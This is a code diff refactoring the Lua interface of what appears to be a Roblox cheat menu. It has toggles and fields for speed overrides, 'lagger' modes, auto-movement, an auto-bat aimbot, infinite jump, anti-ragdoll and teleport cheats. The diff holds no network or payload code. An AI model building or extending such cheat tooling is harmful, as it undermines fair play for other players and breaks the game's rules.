+            for _, b in ipairs(tabButtons) do
+                local on = b == button
+                b.Underline.Visible = on
+                b.TabStroke.Transparency = on and 0.42 or 1
+                TS:Create(b, TweenInfo.new(0.18, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+                    BackgroundTransparency = on and 0.08 or 1,
+                    BackgroundColor3 = on and Color3.fromRGB(25, 100, 220) or Color3.fromRGB(8, 20, 45)}):Play()
+                b.Caption.TextColor3 = on and Color3.fromRGB(240, 250, 255) or Color3.fromRGB(140, 180, 230)
+            end
+        end
+        button.Activated:Connect(select)
+        if i == 1 then select() end
+    end
     local pageCounters = {}
-
     local function getNextOrder(page)
-        if not pageCounters[page] then pageCounters[page] = 0 end
-        pageCounters[page] = pageCounters[page] + 1
+        pageCounters[page] = (pageCounters[page] or 0) + 1
         return pageCounters[page]
     end
-
-    local function mkRow(page, h)
-        local f = Instance.new("Frame", page)
-        f.Size = UDim2.new(1, -4, 0, h or 42)
-        f.BackgroundColor3 = ROW_BG
-        f.BackgroundTransparency = 0
-        f.BorderSizePixel = 0
-        f.LayoutOrder = getNextOrder(page)
-        f.ZIndex = 7
-        Instance.new("UICorner", f).CornerRadius = UDim.new(0, 8)
-
-        local rowStroke = Instance.new("UIStroke", f)
-        rowStroke.Color = ROW_BORDER
-        rowStroke.Thickness = 1
-        rowStroke.Transparency = 1
-        rowStroke.Enabled = false
-
-        hubConnect(f.MouseEnter, function()
-            if f:GetAttribute("ORSOn") or f:GetAttribute("ORSKeepBackground") then return end
-            TS:Create(f, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(28, 28, 28)}):Play()
-        end)
-        hubConnect(f.MouseLeave, function()
-            if f:GetAttribute("ORSOn") or f:GetAttribute("ORSKeepBackground") then return end
-            TS:Create(f, TweenInfo.new(0.15), {BackgroundColor3 = ROW_BG}):Play()
-        end)
-        return f
+    local function mkSect(page, text)
+        local row = MVPUI.new("Frame", page, {Name = "Section", Size = UDim2.new(1, -4, 0, 24), BackgroundTransparency = 1,
+            LayoutOrder = getNextOrder(page), ZIndex = 7})
+        local line = MVPUI.new("Frame", row, {Position = UDim2.fromOffset(1, 12), Size = UDim2.fromOffset(12, 3),
+            BackgroundColor3 = ACCENT_GLOW, BorderSizePixel = 0, ZIndex = 8})
+        MVPUI.round(line, 2)
+        local label = MVPUI.text(row, text:upper(), UDim2.fromOffset(21, 0), UDim2.new(1, -24, 1, 0),
+            11, ACCENT_GLOW, 8)
+        label.Font = Enum.Font.GothamBlack
+        return row
     end
-
-    local function mkLabel(row, txt)
-        local l = Instance.new("TextLabel", row)
-        l.Size = UDim2.new(1, -82, 1, 0)
-        l.Position = UDim2.new(0, 12, 0, 0)
-        l.BackgroundTransparency = 1
-        l.Text = txt
-        l.TextColor3 = Color3.fromRGB(240, 240, 245)
-        l.Font = Enum.Font.GothamBold
-        l.TextSize = 14
-        l.TextXAlignment = Enum.TextXAlignment.Left
-        l.TextTruncate = Enum.TextTruncate.AtEnd
-        l.TextStrokeTransparency = 1
-        l.ZIndex = 8
-        return l
+    local OR_RED = Color3.fromRGB(235, 235, 240)
+    local OR_OFF = Color3.fromRGB(35, 35, 42)
+    local function mkRow(page, height)
+        local h = (height and height > 60) and height or 34
+        local row = MVPUI.new("Frame", page, {Name="Control", Size=UDim2.new(0.93,0,0,h),
+            BackgroundColor3=Color3.fromRGB(24,24,28), BackgroundTransparency=0.30,
+            BorderSizePixel=0, LayoutOrder=getNextOrder(page), ZIndex=7})
+        MVPUI.round(row,12)
+        row.BackgroundColor3 = CARD_BG
+        row.BackgroundTransparency = 0.18
+        local stroke=MVPUI.stroke(row,ACCENT,0.55,1.3)
+        row.MouseEnter:Connect(function() TS:Create(stroke,TweenInfo.new(0.12),{Transparency=0.18,Color=ACCENT_GLOW}):Play(); TS:Create(row,TweenInfo.new(0.12),{BackgroundTransparency=0.05}):Play() end)
+        row.MouseLeave:Connect(function() TS:Create(stroke,TweenInfo.new(0.12),{Transparency=0.55,Color=ACCENT}):Play(); TS:Create(row,TweenInfo.new(0.12),{BackgroundTransparency=0.18}):Play() end)
+        return row
     end
-
-    local function connectTap(button, handler)
-        local pressed, startPosition = nil, nil
-        hubConnect(button.InputBegan, function(input)
-            local kind = input.UserInputType
-            if kind == Enum.UserInputType.MouseButton1 or kind == Enum.UserInputType.Touch then
-                pressed, startPosition = input, input.Position
-            end
-        end)
-        hubConnect(button.InputEnded, function(input)
-            if input == pressed then
-                pressed = nil
-                if (input.Position - startPosition).Magnitude <= 6 then handler() end
-            end
-        end)
-    end
-
-    local mkKeyButton
-    local TOGGLE_KEYS = {
-        ["Auto Left"] = KB.AutoLeft,
-        ["Auto Right"] = KB.AutoRight,
-        ["Auto Bat"] = KB.AutoBat,
-        ["Drop Brainrot"] = KB.DropBrainrot,
-        ["TP Down"] = KB.TPFloor,
-        ["Insta Reset"] = KB.InstaReset,
-    }
-
-    local function paintToggleRow(row, label, on, badge)
-        row:SetAttribute("ORSOn", on and true or false)
-        local info = TweenInfo.new(0.18, Enum.EasingStyle.Quint, Enum.EasingDirection.Out)
-        TS:Create(row, info, {
-            BackgroundColor3 = on and Color3.fromRGB(230, 230, 230) or Color3.fromRGB(18, 18, 18),
-        }):Play()
-        if label then
-            TS:Create(label, info, {
-                TextColor3 = on and Color3.fromRGB(10, 10, 10) or Color3.fromRGB(240, 240, 245),
-            }):Play()
-        end
-        if badge then
-            TS:Create(badge, info, {
-                BackgroundColor3 = on and Color3.fromRGB(40, 40, 40) or Color3.fromRGB(24, 24, 24),
-                TextColor3 = on and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(220, 220, 220),
-            }):Play()
-        end
-    end
-
-    local function styleKeyBadge(kb)
-        kb.AnchorPoint = Vector2.new(0, 0.5)
-        kb.Position = UDim2.new(0, 10, 0.5, 0)
-        kb.Size = UDim2.new(0, 36, 0, 26)
-        kb.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
-        kb.BackgroundTransparency = 0
-        kb.Font = Enum.Font.GothamBold
-        local kbCorner = kb:FindFirstChildOfClass("UICorner")
-        if kbCorner then kbCorner.CornerRadius = UDim.new(0, 7) end
-        local kbStroke = kb:FindFirstChildOfClass("UIStroke")
-        if kbStroke then kbStroke.Enabled = false end
-    end
-
-    local function mkToggle(page, txt, cb)
-        local row = mkRow(page, 35)
-        local toggleLabel = mkLabel(row, txt)
-        toggleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
-        toggleLabel.Position = UDim2.new(0, 0, 0, 0)
-        toggleLabel.Size = UDim2.new(1, 0, 1, 0)
-        toggleLabel.TextXAlignment = Enum.TextXAlignment.Center
-        local toggleKb = TOGGLE_KEYS[txt]
-        local badge
-        if toggleKb then
-            badge = mkKeyButton(row, toggleKb, true)
-            styleKeyBadge(badge)
-            toggleLabel.Position = UDim2.new(0, 56, 0, 0)
-            toggleLabel.Size = UDim2.new(1, -64, 1, 0)
-            toggleLabel.TextXAlignment = Enum.TextXAlignment.Left
-        end
-        local on = false
-        local function sv(s)
-            on = s and true or false
-            paintToggleRow(row, toggleLabel, on, badge)
-        end
-        local clk = Instance.new("TextButton", row)
-        clk.Size = UDim2.new(1, 0, 1, 0)
-        clk.BackgroundTransparency = 1
-        clk.Text = ""
-        clk.AutoButtonColor = false
-        clk.ZIndex = 12
-        connectTap(clk, function()
-            on = not on
-            sv(on)
-            pcall(cb, on)
-            task.defer(saveAllSettings)
-        end)
-        return sv
-    end
-
-    local function mkSelector(parent, default, onStep)
-        local container = Instance.new("Frame", parent)
-        container.Size = UDim2.new(0, 140, 0, 32)
-        container.AnchorPoint = Vector2.new(1, 0.5)
-        container.Position = UDim2.new(1, -10, 0.5, 0)
-        for _, sib in ipairs(parent:GetChildren()) do
-            if sib:IsA("TextLabel") then sib.Size = UDim2.new(0, 84, 1, 0) break end
-        end
-        container.BackgroundColor3 = INP
-        container.BackgroundTransparency = 0.08
-        container.BorderSizePixel = 0
-        container.ZIndex = 8
-        Instance.new("UICorner", container).CornerRadius = UDim.new(1, 0)
-        local containerStroke = Instance.new("UIStroke", container)
-        containerStroke.Color = ROW_BORDER
-        containerStroke.Thickness = 1
-        containerStroke.Transparency = 0.25
-
-        local label = Instance.new("TextLabel", container)
-        label.Size = UDim2.new(1, -56, 1, 0)
-        label.Position = UDim2.new(0, 28, 0, 0)
-        label.BackgroundTransparency = 1
-        label.Text = default
-        label.TextColor3 = WHITE
+    local function mkLabel(row,text)
+        local label = MVPUI.text(row,text,UDim2.new(0.04,0,0,0),UDim2.new(0.62,0,1,0),12,WHITE,8)
         label.Font = Enum.Font.GothamBold
-        label.TextSize = 12
-        label.TextTruncate = Enum.TextTruncate.AtEnd
-        label.ZIndex = 9
-
-        local idleColor = Color3.fromRGB(45, 45, 45)
-        local function arrow(symbol, atRight, direction)
-            local btn = Instance.new("TextButton", container)
-            btn.Size = UDim2.new(0, 28, 1, 0)
-            btn.Position = atRight and UDim2.new(1, -28, 0, 0) or UDim2.new(0, 0, 0, 0)
-            btn.BackgroundTransparency = 1
-            btn.Text = symbol
-            btn.TextColor3 = idleColor
-            btn.Font = Enum.Font.GothamBlack
-            btn.TextSize = 24
-            btn.AutoButtonColor = false
-            btn.ZIndex = 10
-            hubConnect(btn.InputBegan, function(input)
-                local kind = input.UserInputType
-                if kind == Enum.UserInputType.MouseButton1 or kind == Enum.UserInputType.Touch then
-                    TS:Create(btn, TweenInfo.new(0.08), {TextColor3 = WHITE}):Play()
-                    TS:Create(containerStroke, TweenInfo.new(0.08), {Color = getThemeColor(), Transparency = 0.1}):Play()
-                end
-            end)
-            hubConnect(btn.InputEnded, function()
-                TS:Create(btn, TweenInfo.new(0.2), {TextColor3 = idleColor}):Play()
-                TS:Create(containerStroke, TweenInfo.new(0.2), {Color = ROW_BORDER, Transparency = 0.25}):Play()
-            end)
-            connectTap(btn, function()
-                onStep(direction)
-                task.defer(saveAllSettings)
-            end)
-        end
-        arrow("\226\128\185", false, -1)
-        arrow("\226\128\186", true, 1)
+        label.TextScaled = false
+        label.TextWrapped = false
         return label
     end
-
-    local function mkBox(parent, default, w, xOff, cb, reveal)
-        local tb = Instance.new("TextBox", parent)
-        local bw = w or 50
-        local xo = math.max(xOff or 56, bw + 12)
-        tb.Size = UDim2.new(0, bw, 0, 24)
-        tb.Position = UDim2.new(1, -xo, 0.5, -12)
-        tb.BackgroundColor3 = INP
-        tb.BackgroundTransparency = 0.7
-        tb.BorderSizePixel = 0
-        tb.Text = reveal and "..." or tostring(default)
-        tb.TextColor3 = WHITE
-        tb.Font = Enum.Font.GothamBold
-        tb.TextSize = 11
-        tb.ClearTextOnFocus = false
-        tb.ZIndex = 8
-        Instance.new("UICorner", tb).CornerRadius = UDim.new(0, 6)
-        local bs = Instance.new("UIStroke", tb)
-        bs.Color = Color3.fromRGB(160, 160, 160)
-        bs.Thickness = 1.2
-        bs.Transparency = 0.25
-        if reveal then
-            hubConnect(tb.InputBegan, function(input)
-                local kind = input.UserInputType
-                if (kind == Enum.UserInputType.MouseButton1 or kind == Enum.UserInputType.Touch) and not tb:IsFocused() then
-                    tb.Text = tostring(reveal())
-                end
-            end)
-            hubConnect(tb.InputEnded, function(input)
-                local kind = input.UserInputType
-                if kind == Enum.UserInputType.MouseButton1 or kind == Enum.UserInputType.Touch then
-                    task.delay(0.15, function()
-                        if not tb:IsFocused() then tb.Text = "..." end
-                    end)
-                end
-            end)
-        end
-        hubConnect(tb.Focused, function()
-            TS:Create(bs, TweenInfo.new(0.12), {Color = getThemeColor(), Transparency = 0.45}):Play()
-        end)
-        hubConnect(tb.FocusLost, function()
-            TS:Create(bs, TweenInfo.new(0.12), {Color = ROW_BORDER, Transparency = 0.25}):Play()
-            if cb then
-                local n = tonumber(tb.Text)
-                local accepted = n and cb(n)
-                if not reveal then
-                    if n then
-                        if accepted ~= nil then tb.Text = tostring(accepted) end
-                    else
-                        tb.Text = tostring(default)
-                    end
-                end
-                task.defer(function()
-                    saveAllSettings()
-                    tb.TextColor3 = Color3.fromRGB(255, 255, 255)
-                    tb.TextStrokeColor3 = Color3.fromRGB(180, 180, 180)
-                    tb.TextStrokeTransparency = 0.05
-                    bs.Color = Color3.fromRGB(160, 160, 160)
-                    bs.Transparency = 0.15
-                    bs.Thickness = 1.4
-                    task.defer(function()
-                        tb.TextColor3 = Color3.fromRGB(255, 255, 255)
-                        tb.TextStrokeColor3 = Color3.fromRGB(180, 180, 180)
-                        tb.TextStrokeTransparency = 0.05
-                    end)
-                end)
+    local function mkPill(row)
+        local bg=MVPUI.new("Frame",row,{Name="Track",Size=UDim2.fromOffset(38,18),AnchorPoint=Vector2.new(1,0.5),Position=UDim2.new(1,-12,0.5,0),BackgroundColor3=OR_OFF,BorderSizePixel=0,ZIndex=8})
+        MVPUI.round(bg,12)
+        local dot=MVPUI.new("Frame",bg,{Name="Knob",Size=UDim2.fromOffset(14,14),Position=UDim2.new(0.08,0,0.1,0),BackgroundColor3=Color3.new(1,1,1),BorderSizePixel=0,ZIndex=9})
+        MVPUI.round(dot,12)
+        return bg,dot
+    end
+    local function animPill(bg,dot,on)
+        local info = TweenInfo.new(0.28, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+        TS:Create(bg,info,{BackgroundColor3=on and Color3.fromRGB(45,150,255) or Color3.fromRGB(40,55,80)}):Play()
+        TS:Create(dot,info,{Position=on and UDim2.new(0.55,0,0.1,0) or UDim2.new(0.08,0,0.1,0),
+            BackgroundColor3=on and Color3.fromRGB(255,255,255) or Color3.fromRGB(200,200,210)}):Play()
+        local stroke=bg.Parent and bg.Parent:FindFirstChildOfClass("UIStroke")
+        if stroke then TS:Create(stroke,info,{Transparency=on and 0.25 or 0.55, Color=on and Color3.fromRGB(230,230,235) or Color3.fromRGB(120,120,130)}):Play() end
+    end
+    local function mkToggle(page,text,callback)
+        local row=mkRow(page,32); mkLabel(row,text)
+        local bg,dot=mkPill(row); local on=false
+        local function set(value)
+            on=value==true; row:SetAttribute("MVPActive",on); animPill(bg,dot,on)
+            local stroke=row:FindFirstChildOfClass("UIStroke")
+            if stroke then
+                TS:Create(stroke, TweenInfo.new(0.25, Enum.EasingStyle.Quad), {
+                    Transparency = on and 0.2 or 0.55,
+                    Color = on and Color3.fromRGB(230,230,235) or Color3.fromRGB(110,110,120)
+                }):Play()
             end
-            if reveal then tb.Text = "..." end
+            TS:Create(row, TweenInfo.new(0.25, Enum.EasingStyle.Quad), {
+                BackgroundColor3 = on and Color3.fromRGB(40,40,46) or Color3.fromRGB(24,24,28),
+                BackgroundTransparency = on and 0.12 or 0.30
+            }):Play()
+            for _, d in ipairs(row:GetDescendants()) do
+                if d:IsA("TextLabel") and d.Name ~= "Status" then
+                    TS:Create(d, TweenInfo.new(0.22), {
+                        TextColor3 = on and Color3.fromRGB(245,245,250) or Color3.fromRGB(150,150,160)
+                    }):Play()
+                end
+            end
+            local sc = row:FindFirstChild("ToggleScale")
+            if not sc then sc = Instance.new("UIScale"); sc.Name = "ToggleScale"; sc.Parent = row end
+            sc.Scale = 0.94
+            TS:Create(sc, TweenInfo.new(0.28, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {Scale = 1}):Play()
+        end
+        local hit=MVPUI.new("TextButton",row,{Name="ToggleHit",Size=UDim2.fromScale(1,1),Text="",BackgroundTransparency=1,AutoButtonColor=false,ZIndex=10})
+        hit.Activated:Connect(function()
+            local previous=on; set(not on); local ok,err=pcall(callback,on)
+            if not ok then set(previous); warn("[MVP] "..text..": "..tostring(err)) end
+            task.defer(function() pcall(saveAllSettings) end)
         end)
-        return tb
+        return set
+    end
+    local function mkAction(page,text,callback)
+        local row = mkRow(page,32); mkLabel(row,text)
+        local button = MVPUI.new("TextButton",row,{Name="Action",Size=UDim2.new(0.34,0,0,20),Position=UDim2.new(0.63,0,0.5,-10),Text="RUN",BackgroundColor3=Color3.fromRGB(40, 40, 46),TextSize=11,Font=Enum.Font.GothamBold,TextColor3=WHITE,BorderSizePixel=0,AutoButtonColor=false,ZIndex=9})
+        MVPUI.round(button,7); MVPUI.stroke(button,OR_RED,0.35,1)
+        button.Activated:Connect(function() local ok,err=pcall(callback); if not ok then warn("[MVP] "..text..": "..tostring(err)) end end)
+        return button
+    end
+    local function mkSelector(row,default,options,callback)
+        local frame=MVPUI.new("Frame",row,{Name="Selector",Size=UDim2.new(0.34,0,0,20),Position=UDim2.new(0.63,0,0.5,-10),BackgroundColor3=Color3.fromRGB(35,35,35),BorderSizePixel=0,ZIndex=8})
+        MVPUI.round(frame,5); MVPUI.stroke(frame,Color3.fromRGB(80,80,80),0.42,1.5)
+        local label=MVPUI.text(frame,default,UDim2.fromScale(0.20,0),UDim2.fromScale(0.60,1),12,WHITE,9); label.TextXAlignment=Enum.TextXAlignment.Center; label.Font=Enum.Font.GothamBold
+        for i,direction in ipairs({-1,1}) do
+            local b=MVPUI.new("TextButton",frame,{Size=UDim2.new(0.20,0,1,0),Position=UDim2.new(i==1 and 0 or 0.80,0,0,0),BackgroundColor3=Color3.fromRGB(35,35,35),BorderSizePixel=0,Text=direction==-1 and "‹" or "›",TextSize=16,Font=Enum.Font.Bangers,TextColor3=OR_RED,AutoButtonColor=false,ZIndex=9})
+            MVPUI.round(b,5); b.Activated:Connect(function() callback(direction,function(t) label.Text=t end); task.defer(function() pcall(saveAllSettings) end) end)
+        end
+        return label
+    end
+    local function mkBox(row,default,width,xoff,callback)
+        local box=MVPUI.new("TextBox",row,{Size=UDim2.new(0.34,0,0,20),Position=UDim2.new(0.63,0,0.5,-10),Text=tostring(default),BackgroundColor3=Color3.fromRGB(35,35,35),BorderSizePixel=0,Font=Enum.Font.GothamBold,TextSize=13,TextColor3=WHITE,ClearTextOnFocus=false,ZIndex=9})
+        MVPUI.round(box,5); local border=MVPUI.stroke(box,Color3.fromRGB(80,80,80),0.42,1.5); local last=tostring(default)
+        box.Focused:Connect(function() border.Color=OR_RED; border.Transparency=0.10 end)
+        box.FocusLost:Connect(function() border.Color=Color3.fromRGB(80,80,80); border.Transparency=0.42; local v=tonumber(box.Text); if v and v==v and math.abs(v)<math.huge then local ok=pcall(callback,v); if ok then last=box.Text else box.Text=last end else box.Text=last end; task.defer(function() pcall(saveAllSettings) end) end)
+        return box
+    end
+    local function mkKeyButton(row,entry)
+        local function name() return (entry.gp and entry.gp.Name) or (entry.kb and entry.kb.Name) or "None" end
+        local button=MVPUI.new("TextButton",row,{Size=UDim2.new(0.38,0,0,20),Position=UDim2.new(0.59,0,0.5,-10),Text=name(),BackgroundColor3=Color3.fromRGB(35,35,35),TextSize=10,Font=Enum.Font.Bangers,TextColor3=Color3.fromRGB(200,200,210),BorderSizePixel=0,AutoButtonColor=false,ZIndex=9})
+        MVPUI.round(button,5); MVPUI.stroke(button,Color3.fromRGB(80,80,80),0.42,1.5)
+        local connection,axisConnection,timeout,listening=nil,nil,nil,false
+        local function stop() listening=false; _anyKeyListening=false; if connection then connection:Disconnect();connection=nil end; if axisConnection then axisConnection:Disconnect();axisConnection=nil end; if timeout then pcall(task.cancel,timeout);timeout=nil end; button.Text=name();button.TextColor3=WHITE end
+        button.Activated:Connect(function()
+            if listening then stop();return end; if _anyKeyListening then return end; listening=true;_anyKeyListening=true;button.Text="Press a key";button.TextColor3=OR_RED;local started=_tick()
+            local function accept(input) if not listening then return end;if input.KeyCode==Enum.KeyCode.Escape then stop();return end;if not isBindableInput(input) then return end;local controller=isGamepadInput(input);if controller and _tick()-started<0.2 then return end;if controller and (input.KeyCode==Enum.KeyCode.ButtonL2 or input.KeyCode==Enum.KeyCode.ButtonR2) and input.Position.Z<0.55 then return end;if controller then entry.gp=input.KeyCode;entry.kb=nil else entry.kb=input.KeyCode;entry.gp=nil end;stop();pcall(saveAllSettings,true) end
+            connection=UIS.InputBegan:Connect(accept);axisConnection=UIS.InputChanged:Connect(accept);timeout=task.delay(10,stop)
+        end)
+        table.insert(keyButtonRefs,{btn=button,entry=entry});return button
+    end
+    local function addKeybindRow(page, text, entry)
+        local row = mkRow(page, 46)
+        mkLabel(row, text)
+        mkKeyButton(row, entry)
     end
 
-    function mkKeyButton(parent, kbEntry, atCorner)
-        local btn = Instance.new("TextButton", parent)
-        btn.Size = UDim2.new(0, 60, 0, 20)
-        btn.AnchorPoint = Vector2.new(1, 0.5)
-        btn.Position = atCorner and UDim2.new(1, -8, 0.5, 0) or UDim2.new(1, -58, 0.5, 0)
-        btn.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
-        btn.BackgroundTransparency = 0.5
-        btn.BorderSizePixel = 0
-        local function getLabel() return getKeybindDisplayName(kbEntry) end
-        btn.Text = getLabel()
-        btn.TextColor3 = WHITE
-        btn.Font = Enum.Font.GothamBold
-        btn.TextSize = 9
-        btn.ZIndex = 14
-        btn.AutoButtonColor = false
-        btn.TextScaled = true
-        local kbSize = Instance.new("UITextSizeConstraint", btn)
-        kbSize.MaxTextSize = 14
-        kbSize.MinTextSize = 8
-        local kbPad = Instance.new("UIPadding", btn)
-        kbPad.PaddingLeft = UDim.new(0, 3)
-        kbPad.PaddingRight = UDim.new(0, 3)
-        Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 6)
-        local bs = Instance.new("UIStroke", btn)
-        bs.Color = Color3.fromRGB(160, 160, 160)
-        bs.Thickness = 1.2
-        local li = false; local lc; local pv = btn.Text; local listenStart = 0
-        hubConnect(btn.Activated, function()
-            if li then li = false; _anyKeyListening = false; if lc then lc:Disconnect(); lc = nil end; btn.Text = pv; btn.TextColor3 = WHITE; return end
-            pv = btn.Text; li = true; _anyKeyListening = true; listenStart = _tick(); btn.Text = "..."; btn.TextColor3 = WHITE
-            lc = hubConnect(UIS.InputBegan, function(inp)
-                if not li then return end
-                if inp.KeyCode == Enum.KeyCode.Escape then li = false; _anyKeyListening = false; if lc then lc:Disconnect(); lc = nil end; btn.Text = pv; btn.TextColor3 = WHITE; return end
-                local isGp = isGamepadInput(inp)
-                if isGp and _tick()-listenStart < 0.15 then return end
-                if not isBindableInput(inp) then return end
-                btn.Text = inp.KeyCode.Name; pv = inp.KeyCode.Name; btn.TextColor3 = WHITE
-                li = false; _anyKeyListening = false; if lc then lc:Disconnect(); lc = nil end
-                if isGp then
-                    kbEntry.gp = inp.KeyCode; kbEntry.kb = nil
-                    clearDuplicateKeybinds(kbEntry, "gp")
-                else
-                    kbEntry.kb = inp.KeyCode; kbEntry.gp = nil
-                    clearDuplicateKeybinds(kbEntry, "kb")
-                end
-                for _, ref in ipairs(keyButtonRefs) do
-                    ref.btn.Text = getKeybindDisplayName(ref.entry)
-                end
-                task.defer(function() saveAllSettings() end)
-            end)
-        end)
-        table.insert(keyButtonRefs, {btn = btn, entry = kbEntry})
-        return btn
-    end
+    local speedPage = contentPages["Speed"]
 
-    do local row = mkRow(mainPage, 42); mkLabel(row, "Normal Speed"); normalBox = mkBox(row, NS, 50, 56, function(v) if v > 0 and v <= 500 then NS = v; applySpeedNow() end return NS end) end
-    do local row = mkRow(mainPage, 42); mkLabel(row, "Carry Speed"); carryBox = mkBox(row, CS, 50, 56, function(v) if v > 0 and v <= 500 then CS = v; applySpeedNow() end return CS end) end
-    do local row = mkRow(mainPage, 42); mkLabel(row, "Lagger Normal"); laggerBox = mkBox(row, LAGGER_SPEED, 50, 56, function(v) if v > 0 and v <= 500 then LAGGER_SPEED = v; applySpeedNow() end return LAGGER_SPEED end) end
-    do local row = mkRow(mainPage, 42); mkLabel(row, "Lagger Carry"); lagger2Box = mkBox(row, LAGGER_CARRY_SPEED, 50, 56, function(v) if v > 0 and v <= 500 then LAGGER_CARRY_SPEED = v; applySpeedNow() end return LAGGER_CARRY_SPEED end) end
+    mkSect(speedPage, "Speeds")
+    do local row = mkRow(speedPage, 42); mkLabel(row, "Normal Speed"); normalBox = mkBox(row, NS, 50, 56, function(v) if v == v and v > 0 and v < math.huge then NS = v; if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end end end) end
+    do local row = mkRow(speedPage, 42); mkLabel(row, "Carry Speed"); carryBox = mkBox(row, CS, 50, 56, function(v) if v == v and v > 0 and v < math.huge then CS = v; if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end end end) end
+    do local row = mkRow(speedPage, 42); mkLabel(row, "Lagger Normal Speed"); laggerBox = mkBox(row, LAGGER_SPEED, 50, 56, function(v) if v == v and v > 0 and v < math.huge then LAGGER_SPEED = v; if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end end end) end
+    do local row = mkRow(speedPage, 42); mkLabel(row, "Lagger Carry Speed"); lagger2Box = mkBox(row, LAGGER_CARRY_SPEED, 50, 56, function(v) if v == v and v > 0 and v < math.huge then LAGGER_CARRY_SPEED = v; if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end end end) end
 
+    mkSect(speedPage, "Mode")
     do
-        local row = mkRow(mainPage, 35)
-        modeRowRef = row
-        modeTitleLbl = mkLabel(row, "Carry Mode")
+        local row = mkRow(speedPage, 42)
+        mkLabel(row, "Current Mode")
         modeValLbl = Instance.new("TextLabel", row)
-        modeValLbl.Size = UDim2.new(0, 116, 0, 14)
-        modeValLbl.Position = UDim2.new(0, 56, 0, 20)
+        modeValLbl.Size = UDim2.new(0, 110, 1, 0)
+        modeValLbl.Position = UDim2.new(1, -118, 0, 0)
         modeValLbl.BackgroundTransparency = 1
         modeValLbl.Text = "Normal"
-        modeValLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+        modeValLbl.TextColor3 = WHITE
         modeValLbl.Font = Enum.Font.GothamBold
-        modeValLbl.TextSize = 10
-        modeValLbl.TextXAlignment = Enum.TextXAlignment.Left
+        modeValLbl.TextSize = 12
+        modeValLbl.TextXAlignment = Enum.TextXAlignment.Right
         modeValLbl.ZIndex = 8
-        modeBadgeRef = mkKeyButton(row, KB.CarryToggle, true)
-        styleKeyBadge(modeBadgeRef)
         local clk = Instance.new("TextButton", row)
         clk.Size = UDim2.new(1,0,1,0)
         clk.BackgroundTransparency = 1
         clk.Text = ""
         clk.AutoButtonColor = false
         clk.ZIndex = 8
-        hubConnect(clk.MouseButton1Click, function() toggleCarryMode() end)
+        clk.MouseButton1Click:Connect(function() toggleCarryMode() end)
     end
 
-    do
-        local row = mkRow(mainPage, 35)
-        laggerRowRef = row
-        laggerTitleLbl = mkLabel(row, "Lagger Mode")
-        laggerValLbl = Instance.new("TextLabel", row)
-        laggerValLbl.Size = UDim2.new(0, 116, 0, 14)
-        laggerValLbl.Position = UDim2.new(0, 56, 0, 20)
-        laggerValLbl.BackgroundTransparency = 1
-        laggerValLbl.Text = ""
-        laggerValLbl.TextColor3 = Color3.fromRGB(31, 43, 91)
-        laggerValLbl.Font = Enum.Font.GothamBold
-        laggerValLbl.TextSize = 10
-        laggerValLbl.TextXAlignment = Enum.TextXAlignment.Left
-        laggerValLbl.ZIndex = 8
-        laggerBadgeRef = mkKeyButton(row, KB.LaggerMode, true)
-        styleKeyBadge(laggerBadgeRef)
-        local lagClk = Instance.new("TextButton", row)
-        lagClk.Size = UDim2.new(1,0,1,0)
-        lagClk.BackgroundTransparency = 1
-        lagClk.Text = ""
-        lagClk.AutoButtonColor = false
-        lagClk.ZIndex = 8
-        hubConnect(lagClk.MouseButton1Click, function() toggleLaggerCycle() end)
-        refreshSpeedModeLabel()
-    end
-
-    autoLeftSetVisual = mkToggle(mainPage, "Auto Left", function(on)
+    mkSect(speedPage, "Auto Move")
+    autoLeftSetVisual = mkToggle(speedPage, "Auto Left", function(on)
         autoLeftEnabled = on
         if on then startAutoLeft() else stopAutoLeft() end
         if mobSetAutoLeft then mobSetAutoLeft(on) end
     end)
-    autoRightSetVisual = mkToggle(mainPage, "Auto Right", function(on)
+    autoRightSetVisual = mkToggle(speedPage, "Auto Right", function(on)
         autoRightEnabled = on
         if on then startAutoRight() else stopAutoRight() end
         if mobSetAutoRight then mobSetAutoRight(on) end
     end)
-    setInfJumpVisual = mkToggle(mainPage, "Infinite Jump", function(on)
-        infJumpEnabled = on
-        if on then InfiniteJump.start() else InfiniteJump.stop() end
-    end)
-    setInfJumpVisual(infJumpEnabled)
 
-    setAntiRagVisual = mkToggle(mainPage, "Anti Ragdoll", function(on)
-        if on then startAntiRagdoll(); antiRagdollMode = "on" else stopAntiRagdoll(); antiRagdollMode = "off" end
-        saveAllSettings()
-    end)
-    if setAntiRagVisual then setAntiRagVisual(antiRagdollMode == "on") end
-
-    setAntiDieVisual = mkToggle(mainPage, "Anti Die", function(on)
-        antiDieEnabled = on
-        if on then AntiDieModule.start() else AntiDieModule.stop() end
-        saveAllSettings()
-    end)
-    if setAntiDieVisual then setAntiDieVisual(antiDieEnabled) end
-
-    setUnwalkVisual = mkToggle(mainPage, "Unwalk", function(on)
-        unwalkEnabled = on
-        if on then startUnwalk() else stopUnwalk() end
-    end)
-
-    autoBatSetVisual = mkToggle(mainPage, "Auto Bat", function(on)
-        if on then enableAutoBat() else disableAutoBat() end
-        if mobSetAutoBat then mobSetAutoBat(on) end
-    end)
+    mkSect(speedPage, "Engine")
     do
-        local row = mkRow(mainPage, 42)
-        mkLabel(row, "Speed Aimbot")
-        batAimbotSpeedBox = mkBox(row, AIMBOT_SPEED, 50, 56, function(v)
-            AIMBOT_SPEED = _clamp(_floor(v + 0.5), 8, 120)
-            if batAimbotSpeedBox then batAimbotSpeedBox.Text = tostring(AIMBOT_SPEED) end
-            saveAllSettings()
+        local row = mkRow(speedPage, 46)
+        mkLabel(row, "Speed Motor")
+        MVPUI.motorLabel = mkSelector(row, useVenixCarryEngine and "Carry Boost" or "Direct", {"Direct", "Carry Boost"}, function(direction, update)
+            useVenixCarryEngine = not useVenixCarryEngine
